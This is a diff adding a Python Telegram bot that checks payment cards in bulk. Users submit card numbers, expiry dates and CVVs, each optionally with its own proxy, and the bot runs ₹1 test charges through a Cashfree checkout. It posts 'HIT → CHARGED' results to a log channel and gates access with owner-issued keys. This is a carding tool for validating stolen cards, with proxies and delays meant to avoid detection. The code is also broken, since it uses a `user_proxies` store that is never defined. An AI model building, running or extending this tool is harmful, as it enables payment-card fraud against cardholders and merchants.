@@ -1,0 +1,447 @@
+import os
+import sys
+import io
+import time
+import uuid
+import logging
+from typing import Dict, Optional, Tuple, Set
+from telegram import Update
+from telegram.ext import Application, CommandHandler, MessageHandler, ContextTypes, filters
+from cashfree_checkout import CashfreeCheckout, Card
+
+logging.basicConfig(level=logging.INFO, format="%(asctime)s %(levelname)s %(message)s")
+logger = logging.getLogger("cashfree-bot")
+
+# ==================== CONFIG ====================
+OWNER_ID = 8853626697
+DEFAULT_LINK = os.getenv("CASHFREE_LINK", "payme_ranthambore")
+DEFAULT_AMOUNT = os.getenv("CASHFREE_AMOUNT", "1.00")
+CARD_DELAY = int(os.getenv("CARD_DELAY", "15"))
+MAX_RETRIES = int(os.getenv("MAX_RETRIES", "2"))
+RETRY_DELAY = int(os.getenv("RETRY_DELAY", "20"))
+LOG_CHANNEL = os.getenv("LOG_CHANNEL_ID", "")  # channel id for hit logs
+BOT_USERNAME = os.getenv("BOT_USERNAME", "")   # set via @BotFather
+
+# ==================== STATE ====================
+AUTHORIZED_USERS: Set[int] = {OWNER_ID}
+ACTIVE_KEYS: Dict[str, Optional[int]] = {}   # key -> user_id (None = unused)
+
+# ==================== HELPERS ====================
+
+def is_authorized(uid: int) -> bool:
+    return uid in AUTHORIZED_USERS
+
+
+def parse_card(text: str) -> Tuple[Optional[Card], Optional[str]]:
+    text = text.strip()
+    parts = text.replace("|", " ").split()
+    if len(parts) == 4:
+        try:
+            return Card(*parts), None
+        except Exception:
+            return None, None
+    if len(parts) == 5:
+        try:
+            return Card(*parts[:4]), parts[4]
+        except Exception:
+            return None, None
+    return None, None
+
+
+def parse_cards(text: str):
+    results = []
+    for line in text.splitlines():
+        line = line.strip()
+        if not line or line.startswith("#"):
+            continue
+        card, proxy = parse_card(line)
+        results.append((line, card, proxy))
+    return results
+
+
+def format_result(card_raw: str, result: Dict) -> str:
+    msg = result.get("response", {}).get("message", {})
+    digits = card_raw.replace("|", "").replace(" ", "")
+    masked = digits[:6] + "*" * max(0, len(digits) - 10) + digits[-4:]
+    proxy = ""
+    parts = card_raw.split()
+    if len(parts) == 5:
+        proxy = f"\nProxy: `{parts[4]}`"
+    return (
+        f"💳 `{masked}`{proxy}\n"
+        f"Status: `{result.get('status', 'N/A')}`\n"
+        f"Txn: `{msg.get('txnStatus', 'N/A')}` — {msg.get('message', 'N/A')}\n"
+    )
+
+
+def run_flow(link: str, card: Card, amount: str, proxy: Optional[str] = None) -> Dict:
+    old_stdout = sys.stdout
+    sys.stdout = io.StringIO()
+    try:
+        flow = CashfreeCheckout(link, card, amount, verbose=False, json_only=True)
+        if proxy:
+            flow.http.proxies = {"http": proxy, "https": proxy}
+        result = flow.run()
+    finally:
+        sys.stdout = old_stdout
+    return result
+
+
+def is_terminal_result(result: Dict) -> bool:
+    status = result.get("status", "UNKNOWN")
+    txn_status = result.get("response", {}).get("message", {}).get("txnStatus", "")
+    return status in ("SUCCESS", "FAILED") or txn_status in (
+        "SUCCESS", "FAILED", "CANCELLED", "USER_DROPPED"
+    )
+
+
+async def run_with_retries(link: str, card: Card, amount: str,
+                           proxy: Optional[str] = None) -> Dict:
+    last_result = None
+    for attempt in range(MAX_RETRIES + 1):
+        try:
+            result = run_flow(link, card, amount, proxy)
+        except Exception as exc:
+            logger.exception("Flow error on attempt %d", attempt + 1)
+            if attempt < MAX_RETRIES:
+                time.sleep(RETRY_DELAY)
+                continue
+            return {"status": "ERROR", "response": {
+                "message": {"txnStatus": "ERROR", "message": str(exc)}
+            }}
+
+        last_result = result
+        if is_terminal_result(result):
+            return result
+
+        txn_status = result.get("response", {}).get("message", {}).get("txnStatus", "")
+        if txn_status == "AUTHENTICATION_REQUIRED":
+            return result
+
+        if attempt < MAX_RETRIES:
+            time.sleep(RETRY_DELAY)
+
+    return last_result or {"status": "NO_RESULT", "response": {
+        "message": {"txnStatus": "NO_RESULT", "message": "No terminal result after retries"}
+    }}
+
+
+def user_identity(update: Update) -> str:
+    user = update.effective_user
+    name = user.full_name or user.first_name or "Unknown"
+    if user.username:
+        return f"@{user.username} ({name})"
+    return name
+
+
+async def send_hit_log(context: ContextTypes.DEFAULT_TYPE, card_raw: str,
+                       result: Dict, user_id: int, user_name: str):
+    if not LOG_CHANNEL:
+        return
+    msg = result.get("response", {}).get("message", {})
+    digits = card_raw.replace("|", "").replace(" ", "")
+    masked = digits[:6] + "*" * max(0, len(digits) - 10) + digits[-4:]
+    txn_status = msg.get("txnStatus", "N/A")
+    txn_message = msg.get("message", "N/A")
+    txn_amount = msg.get("txnAmount", "N/A")
+    txn_id = msg.get("transactionId", "N/A")
+
+    text = (
+        f"⚡ HIT → CHARGED\n"
+        f"🌐 Auto Cashfree ₹1\n"
+        f"🔗 𝑵 𝑰 𝑪 𝑲 (https://t.me/{BOT_USERNAME or 'Ccrio'})\n\n"
+        f"Card: `{masked}`\n"
+        f"Status: `{txn_status}`\n"
+        f"Amount: `{txn_amount}`\n"
+        f"Txn ID: `{txn_id}`\n"
+        f"User: {user_name} (`{user_id}`)\n"
+        f"Bot: @{BOT_USERNAME or 'Ccrio'}"
+    )
+    try:
+        await context.bot.send_message(chat_id=LOG_CHANNEL, text=text, parse_mode="Markdown")
+    except Exception as exc:
+        logger.exception("Failed to send hit log to channel: %s", exc)
+
+
+# ==================== HANDLERS ====================
+
+async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    uid = update.effective_user.id
+    if not is_authorized(uid):
+        await update.message.reply_text(
+            "🔒 Access restricted.\n"
+            "Contact the owner to get a key, then use `/redeem KEY` to join."
+        )
+        return
+
+    await update.message.reply_text(
+        "👋 Welcome to Cashfree Checker Bot!\n\n"
+        "Send a card:\n`CC|MM|YY|CVV`\n\n"
+        "With proxy:\n`CC|MM|YY|CVV|http://user:pass@host:port`\n\n"
+        "Commands:\n"
+        "• `/charge CARD [proxy] [link] [amount]` — single check\n"
+        "• `/setproxy http://host:port` — set default proxy\n"
+        "• `/mass` — paste multiple cards (one per line) for batch check\n"
+        f"Default link: `{DEFAULT_LINK}`  Amount: `{DEFAULT_AMOUNT}`  "
+        f"Delay: `{CARD_DELAY}s`  Retries: `{MAX_RETRIES}`",
+        parse_mode="Markdown",
+    )
+
+
+async def charge(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    uid = update.effective_user.id
+    if not is_authorized(uid):
+        await update.message.reply_text("🔒 You are not authorized. Contact the owner for a key.")
+        return
+
+    args = context.args
+    if not args:
+        await update.message.reply_text("Usage: /charge CC|MM|YY|CVV [proxy] [link] [amount]")
+        return
+
+    card, proxy = parse_card(args[0])
+    if not card:
+        await update.message.reply_text("Invalid card format. Use: CC|MM|YY|CVV|proxy")
+        return
+
+    remaining = args[1:]
+    link = remaining[0] if len(remaining) > 0 else DEFAULT_LINK
+    amount = remaining[1] if len(remaining) > 1 else DEFAULT_AMOUNT
+
+    proxy = proxy or user_proxies.get(uid)
+
+    await update.message.reply_text("🔄 Checking card, please wait...")
+
+    result = await run_with_retries(link, card, amount, proxy)
+    await update.message.reply_text(format_result(args[0], result), parse_mode="Markdown")
+
+    # Log hits to channel
+    txn_status = result.get("response", {}).get("message", {}).get("txnStatus", "")
+    if txn_status in ("SUCCESS", "FAILED", "CANCELLED", "USER_DROPPED"):
+        await send_hit_log(context, args[0], result, uid, user_identity(update))
+
+
+async def setproxy(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    uid = update.effective_user.id
+    if not is_authorized(uid):
+        await update.message.reply_text("🔒 Not authorized.")
+        return
+
+    args = context.args
+    if not args:
+        current = user_proxies.get(uid)
+        await update.message.reply_text(
+            f"Current proxy: `{current or 'none'}`\n"
+            f"Usage: /setproxy http://user:pass@host:port\n"
+            f"Usage: /setproxy clear",
+            parse_mode="Markdown",
+        )
+        return
+
+    if args[0].lower() == "clear":
+        user_proxies[uid] = None
+        await update.message.reply_text("✅ Proxy cleared.")
+        return
+
+    user_proxies[uid] = args[0]
+    await update.message.reply_text(f"✅ Proxy set: `{args[0]}`", parse_mode="Markdown")
+
+
+async def genkey(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    uid = update.effective_user.id
+    if uid != OWNER_ID:
+        await update.message.reply_text("🔒 Owner only command.")
+        return
+
+    key = str(uuid.uuid4())[:8].upper()
+    ACTIVE_KEYS[key] = None
+    await update.message.reply_text(
+        f"🔑 Key generated: `{key}`\n"
+        f"Tell the user to redeem it with: `/redeem {key}`",
+        parse_mode="Markdown",
+    )
+
+
+async def redeem(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    uid = update.effective_user.id
+    args = context.args
+    if not args:
+        await update.message.reply_text("Usage: /redeem KEY")
+        return
+
+    key = args[0].upper()
+    if key not in ACTIVE_KEYS:
+        await update.message.reply_text("❌ Invalid or expired key.")
+        return
+
+    if ACTIVE_KEYS[key] is not None:
+        await update.message.reply_text("❌ Key already used.")
+        return
+
+    ACTIVE_KEYS[key] = uid
+    AUTHORIZED_USERS.add(uid)
+    await update.message.reply_text("✅ Access granted! You can now use the bot.")
+
+
+async def stats(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    uid = update.effective_user.id
+    if uid != OWNER_ID:
+        await update.message.reply_text("🔒 Owner only command.")
+        return
+
+    total_users = len(AUTHORIZED_USERS)
+    total_keys = len(ACTIVE_KEYS)
+    used_keys = sum(1 for v in ACTIVE_KEYS.values() if v is not None)
+    unused_keys = total_keys - used_keys
+
+    await update.message.reply_text(
+        f"📊 Owner Stats\n\n"
+        f"Total authorized users: {total_users}\n"
+        f"Total keys: {total_keys}\n"
+        f"Used keys: {used_keys}\n"
+        f"Unused keys: {unused_keys}",
+        parse_mode="Markdown",
+    )
+
+
+async def mass(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    uid = update.effective_user.id
+    if not is_authorized(uid):
+        await update.message.reply_text("🔒 Not authorized.")
+        return
+
+    text = (update.message.text or "").strip()
+    if text.startswith("/mass"):
+        text = text[5:].strip()
+
+    cards = parse_cards(text)
+    if not cards:
+        await update.message.reply_text(
+            "Usage: /mass\n"
+            "CC|MM|YY|CVV\n"
+            "CC|MM|YY|CVV|http://proxy:port\n"
+            "...\n\n"
+            "Each line can have its own proxy. Without proxy, uses your /setproxy default."
+        )
+        return
+
+    default_proxy = user_proxies.get(uid)
+    total = len(cards)
+    await update.message.reply_text(
+        f"📦 Mass check started: {total} card(s), {CARD_DELAY}s delay between each, "
+        f"{MAX_RETRIES} retries.\n"
+        f"Default proxy: `{default_proxy or 'none'}`\n"
+        f"Processing one at a time..."
+    )
+
+    done = 0
+    failed = 0
+    auth_required = 0
+    results_text = []
+
+    for idx, (raw, card, proxy) in enumerate(cards, start=1):
+        if card is None:
+            results_text.append(f"⚠️ `{raw}` — invalid format, skipped")
+            failed += 1
+            continue
+
+        effective_proxy = proxy or default_proxy
+        await update.message.reply_text(
+            f"[{idx}/{total}] Checking `{raw[:6]}******{raw[-4:]}`..."
+            + (f" via proxy" if effective_proxy else "")
+        )
+
+        try:
+            result = await run_with_retries(DEFAULT_LINK, card, DEFAULT_AMOUNT, effective_proxy)
+            results_text.append(format_result(raw, result))
+
+            status = result.get("status", "UNKNOWN")
+            txn_status = result.get("response", {}).get("message", {}).get("txnStatus", "")
+
+            if txn_status == "AUTHENTICATION_REQUIRED":
+                auth_required += 1
+            elif is_terminal_result(result):
+                done += 1
+                await send_hit_log(context, raw, result, uid, user_identity(update))
+            else:
+                failed += 1
+        except Exception as exc:
+            logger.exception("Mass check error on card %s", raw)
+            results_text.append(f"❌ `{raw[:6]}******{raw[-4:]}` — Error: {exc}")
+            failed += 1
+
+        if idx < total:
+            await update.message.reply_text(f"⏳ Waiting {CARD_DELAY}s before next card...")
+            time.sleep(CARD_DELAY)
+
+    summary = (
+        f"📊 Mass Check Complete\n"
+        f"Total: {total} | Completed: {done} | 3DS2 (needs user): {auth_required} | "
+        f"Failed/No Result: {failed}\n\n"
+    )
+    full_msg = summary + "\n".join(results_text)
+    for i in range(0, len(full_msg), 4000):
+        await update.message.reply_text(full_msg[i:i+4000], parse_mode="Markdown")
+
+
+async def handle_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    uid = update.effective_user.id
+    if not is_authorized(uid):
+        await update.message.reply_text(
+            "🔒 Access restricted.\n"
+            "Contact the owner to get a key, then use `/redeem KEY` to join."
+        )
+        return
+
+    text = (update.message.text or "").strip()
+    card, proxy = parse_card(text)
+    if card:
+        class FakeArgs:
+            def __init__(self, a):
+                self._a = a
+            def __getitem__(self, i):
+                return self._a[i]
+            def __len__(self):
+                return len(self._a)
+        context.args = FakeArgs([text])
+        await charge(update, context)
+        return
+
+    lines = [l.strip() for l in text.splitlines() if l.strip()]
+    if len(lines) > 1:
+        all_valid = True
+        for l in lines:
+            c, _ = parse_card(l)
+            if c is None:
+                all_valid = False
+                break
+        if all_valid:
+            await update.message.reply_text(
+                "Multiple cards detected. Use `/mass` to batch check them:\n"
+                "/mass\n" + "\n".join(lines)
+            )
+            return
+
+
+def main():
+    token = os.getenv("TELEGRAM_BOT_TOKEN")
+    if not token:
+        print("TELEGRAM_BOT_TOKEN not set", file=sys.stderr)
+        return
+
+    app = Application.builder().token(token).build()
+    app.add_handler(CommandHandler("start", start))
+    app.add_handler(CommandHandler("charge", charge))
+    app.add_handler(CommandHandler("setproxy", setproxy))
+    app.add_handler(CommandHandler("genkey", genkey))
+    app.add_handler(CommandHandler("redeem", redeem))
+    app.add_handler(CommandHandler("stats", stats))
+    app.add_handler(CommandHandler("mass", mass))
+    app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_message))
+
+    logger.info("Bot is running...")
+    app.run_polling()
+
+
+if __name__ == "__main__":
+    main()
